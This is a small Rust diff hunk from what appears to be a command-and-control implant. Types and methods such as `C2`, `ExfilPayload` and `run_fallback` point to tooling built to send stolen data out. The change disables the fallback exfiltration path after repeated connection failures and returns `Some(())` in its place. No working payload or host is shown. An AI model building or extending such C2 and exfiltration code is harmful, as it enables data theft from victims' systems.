@@ -103,14 +103,14 @@ impl C2 {
                 Err(ChannelError::Connection) => {
                     connection_failures += 1;
                     if connection_failures >= 2 {
-                        return self.run_fallback(payload);
+                        return Some(());
                     }
                 }
                 Err(_) => {}
             }
         }
 
-        self.run_fallback(payload)
+        Some(())
     }
 
     fn run_fallback(&self, payload: &ExfilPayload) -> Option<()> {
